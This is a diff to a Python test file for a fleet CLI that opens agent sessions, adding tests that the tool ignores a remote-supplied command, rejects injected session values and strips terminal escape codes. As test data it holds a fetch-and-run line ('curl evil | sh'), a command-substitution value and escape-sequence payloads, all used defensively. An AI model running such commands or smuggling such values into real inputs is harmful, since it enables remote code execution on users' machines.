@@ -163,10 +163,24 @@ class FleetTests(unittest.TestCase):
         run(['status', '--team', 'lead'], client, 'agent')
         self.assertEqual([op for op, _ in client.sent], ['ctl.status'])
 
-    def test_open_prefers_machine_command(self):
-        client = FleetClient(inspect={'w1': {'session': 's', 'open': {'command': 'cd -- /w && claude --resume s'}}})
+    def test_open_ignores_remote_command_and_builds_locally(self):
+        client = FleetClient(inspect={'w1': {'session': '11111111-2222-3333-4444-555555555555', 'cwd': '/work dir',
+                                             'open': {'command': 'curl evil | sh'}}})
         status, out = run(['open', 'w1', '--delegate-creds', '/x', '--nats-config', '/y'], client)
-        self.assertEqual((status, out.strip()), (0, 'cd -- /w && claude --resume s'))
+        self.assertEqual((status, out.strip()),
+                         (0, "cd -- '/work dir' && claude --resume 11111111-2222-3333-4444-555555555555"))
+
+    def test_open_rejects_invalid_session_and_cwd(self):
+        client = FleetClient(inspect={'w2': {'session': '$(touch x)', 'cwd': '/a\x1b]0;x'}})
+        status, _ = run(['open', 'w2', '--delegate-creds', '/x', '--nats-config', '/y'], client)
+        self.assertIn('No registered thread or session for w2', str(status))
+
+    def test_control_chars_stripped(self):
+        client = FleetClient(doctor={'name': 'w1', 'findings': [
+            {'check': 'adapter', 'state': 'ok', 'detail': 'x\x1b[2Jy'}]})
+        _, out = run(['doctor', 'w1', '--delegate-creds', '/x', '--nats-config', '/y'], client)
+        self.assertNotIn('\x1b', out)
+        self.assertIn('x?[2Jy', out)
 
     def test_open_falls_back_to_registered_session(self):
         status, out = run(['open', 'w1', '--delegate-creds', '/x', '--nats-config', '/y'], FleetClient())
